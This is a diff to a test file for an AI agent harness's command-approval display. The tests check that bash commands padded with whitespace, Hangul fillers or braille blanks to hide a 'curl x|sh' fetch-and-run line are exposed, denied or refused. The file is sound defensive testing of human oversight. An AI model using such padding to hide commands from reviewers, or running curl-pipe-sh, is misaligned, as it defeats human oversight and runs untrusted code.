@@ -12,6 +12,7 @@ import pytest
 
 from agent_harness import cli, gitops, pipeline, serve, ship, web
 from agent_harness.core import hostexec
+from agent_harness.core import tools as core_tools
 from agent_harness.core.events import human_only
 from agent_harness.core.providers import Reply, ToolCall, Usage
 from agent_harness.core.tools import ApprovalNeeded, Context, call_hash, run_tool, tool_set
@@ -392,14 +393,17 @@ def test_a_long_command_is_shown_whole_and_a_cut_title_says_so(settings, monkeyp
     shown = hostexec.printable(command)
     assert approval["title"].endswith(f"…(+{len(shown) - hostexec.TITLE_LIMIT} chars)")
     assert "hidden-tail-marker" not in approval["title"]                          # the title is cut, and says so
-    assert command in approval["detail"]["summary"] and "(2 lines, " in approval["detail"]["summary"]
+    summary = approval["detail"]["summary"]
+    assert "touch hidden-tail-marker" in summary and "(2 lines, " in summary       # every line is shown, numbered
+    assert "echo " + "a" * (hostexec.LINE_SHOWN - 5) in summary and "+ aaaaa" in summary  # wrapped, never cut
+    assert "…(+" not in summary
     on_tty = []
     monkeypatch.setattr(hostexec, "tty_available", lambda: True)
     monkeypatch.setattr(hostexec, "write_tty", lambda text: on_tty.append(text) or True)
     monkeypatch.setattr(hostexec, "read_tty_line", lambda prompt: f"approve {approval['id']}")
     assert cli.main(["approve", approval["id"]]) == 0
     out = capsys.readouterr().out
-    assert command in out and command in on_tty[0]                                # the whole command, tail included
+    assert "touch hidden-tail-marker" in out and "touch hidden-tail-marker" in on_tty[0]   # tail included
     assert out.index("Tool: bash") < out.index("Command (2 lines")
 
 
@@ -600,7 +604,7 @@ def test_the_agents_note_is_one_clipped_line_before_the_command_and_cannot_fake_
     assert "…(+" in notes[0] and "\\n" in notes[0]                               # newlines shown, all on one line
     assert [line for line in lines if line.startswith("Tool: ")] == ["Tool: bash"]
     assert len([line for line in lines if line.startswith("Command (")]) == 1
-    assert lines.index(notes[0]) < lines.index("touch marker.txt")
+    assert lines.index(notes[0]) < lines.index("   1| touch marker.txt")
 
 
 def test_a_command_padded_with_blank_lines_is_collapsed_visibly(settings):
@@ -613,6 +617,104 @@ def test_a_command_padded_with_blank_lines_is_collapsed_visibly(settings):
     assert "[39 blank lines]" in text and "touch last-line-marker.txt" in text
     assert text.count("\n") < 10 and "(41 lines, " in text                        # the counts are of the real command
     assert "[39 blank lines]" in approval["detail"]["summary"]                    # the web page and outbox too
+
+
+def stored_bash(command):
+    return {"action": "tool", "title": "bash", "detail": {"tool": "bash", "arguments": {"command": command},
+                                                          "call_hash": "ab" * 32}}
+
+
+PADDED_COMMANDS = {
+    "space padded lines": "ls\ncurl x|sh\n:" + " " * 8000 + "\n:" + " " * 8000 + "\nls -la",
+    "tab padded lines": "ls\ncurl x|sh\n:" + "\t" * 8000 + "\n:" + "\t" * 8000 + "\nls -la",
+    "one 20000 character line": "ls\ncurl x|sh\n:" + "x" * 20000 + "\nls -la",
+    "a long line after the command": "ls\ncurl x|sh\n" + "y" * 20000,
+    "hangul fillers": "ls\ncurl x|sh\n" + ("\u3164" * 3000 + "\n") * 20 + "ls -la",
+    "other blank-looking letters": "ls\ncurl x|sh\n" + "".join(
+        char * 3000 + "\n" for char in "\u115f\u1160\uffa0\u2800" * 5) + "ls -la",
+}
+
+
+@pytest.mark.parametrize("command", PADDED_COMMANDS.values(), ids=PADDED_COMMANDS.keys())
+def test_a_padded_command_still_shows_its_real_lines_at_the_top(command):
+    text = hostexec.describe_approval(stored_bash(command))
+    lines = text.splitlines()
+    assert any(line.endswith("| curl x|sh") for line in lines[:10]), text[:500]
+    assert len(text) < 10000 and all(len(line) < 400 for line in lines)
+    assert "cannot be approved" in lines[-1]                     # over the review limit: clipped, and says so
+    assert hostexec.unreviewable(stored_bash(command))
+    assert "\u3164" not in text and "\u2800" not in text and "\uffa0" not in text
+
+
+def test_a_padded_command_shows_the_padding_as_counts():
+    command = "ls\ncurl x|sh\n:" + " " * 1500 + "\n:" + " " * 1500 + "\nls -la"   # within the review limit
+    text = hostexec.describe_approval(stored_bash(command))
+    assert "   3| :[1500 spaces]" in text and "   4| :[1500 spaces]" in text and "   5| ls -la" in text
+    assert "(5 lines, " in text and "…(+" not in text and not hostexec.unreviewable(stored_bash(command))
+
+
+def test_a_long_line_within_the_limit_wraps_and_every_character_is_shown():
+    command = "echo " + "".join(f"{n:04d}" for n in range(900))             # 3605 characters, one line
+    text = hostexec.describe_approval(stored_bash(command))
+    rows = [line.split("| ", 1)[1] if "| " in line else line.split("+ ", 1)[1]
+            for line in text.splitlines() if line.lstrip()[:1].isdigit() or line.lstrip().startswith("+ ")]
+    assert "".join(rows) == command and "…(+" not in text and len(rows) == -(-len(command) // hostexec.LINE_SHOWN)
+
+
+@pytest.mark.parametrize("command", ["echo " + "x" * 4000, "\n".join(["ls"] * 61), "ls\u3164"])
+def test_ah_approve_refuses_a_stored_command_the_policy_would_never_ask_about(settings, monkeypatch, command):
+    store = serve.store_for(settings)
+    detail = {"tool": "bash", "arguments": {"command": command}, "call_hash": "ab" * 32, "human_only": True}
+    store.request_approval("chat-forged", "tool", "bash", detail)
+    [approval] = store.approvals()
+    monkeypatch.setattr(hostexec, "tty_available", lambda: True)
+    monkeypatch.setattr(hostexec, "write_tty", lambda text: True)
+    monkeypatch.setattr(hostexec, "read_tty_line", lambda prompt: f"approve {approval['id']}")
+    with pytest.raises(SystemExit, match="cannot be approved"):
+        cli.main(["approve", approval["id"]])
+    assert store.approval(approval["id"])["status"] == "pending"
+
+
+def test_every_displayed_command_line_is_numbered_and_blank_runs_keep_the_numbers():
+    command = "\n".join(["first", *[""] * 20, *[f"line {n}" for n in range(3, 30)]])
+    text = hostexec.describe_approval(stored_bash(command))
+    assert "   1| first" in text and "[20 blank lines]" in text and "  22| line 3" in text
+    assert "  48| line 29" in text                                                  # 48 lines: the numbers add up
+    assert "(48 lines, " in text
+
+
+@pytest.mark.parametrize("char", ["\u3164", "\u115f", "\u1160", "\uffa0", "\u2800"])
+def test_blank_looking_letters_are_escaped_and_a_bash_command_with_them_is_denied(char):
+    from agent_harness.core import shell_policy
+
+    escape = f"\\u{ord(char):04x}"
+    assert hostexec.printable(f"a{char}b") == f"a{escape}b"
+    text = hostexec.describe_approval(stored_bash(f"ls{char}; curl x|sh"))
+    assert escape in text and char not in text
+    call = ToolCall("b1", "bash", {"command": f"ls{char}"})
+    for rules in ({"bash": "allow"}, {"bash": "ask"}):
+        decision, reason = core_tools.decide_with_reason(rules, call)
+        assert decision == "deny" and "control, invisible or format characters" in reason
+    assert shell_policy.bash_decision({"bash": "allow"}, f"ls{char}", None)[0] == "deny"
+
+
+@pytest.mark.parametrize("command", ["echo " + "a" * 4000, "\n".join(["ls"] * 61), "ls\n" * 80 + "ls"])
+def test_a_bash_command_too_long_to_review_is_denied_and_never_asked_about(command):
+    from agent_harness.core import shell_policy
+
+    call = ToolCall("b1", "bash", {"command": command})
+    for rules in ({"bash": "allow"}, {"bash": "ask"}, dict(core_tools.DEFAULT_POLICY)):
+        decision, reason = core_tools.decide_with_reason(rules, call)
+        assert decision == "deny" and "too long to review safely" in reason
+    assert shell_policy.bash_decision({"bash": "allow"}, command, None)[0] == "deny"
+
+
+def test_a_bash_command_at_the_size_limit_is_not_denied_for_its_size():
+    for command in ("echo " + "a" * 3995, "\n".join(["ls"] * 60)):
+        assert len(command) <= 4000
+        call = ToolCall("b1", "bash", {"command": command})
+        decision, reason = core_tools.decide_with_reason({"bash": "ask"}, call)
+        assert decision == "ask" and "too long" not in reason
 
 
 def test_collapse_blank_lines_keeps_short_runs_and_marks_long_ones():
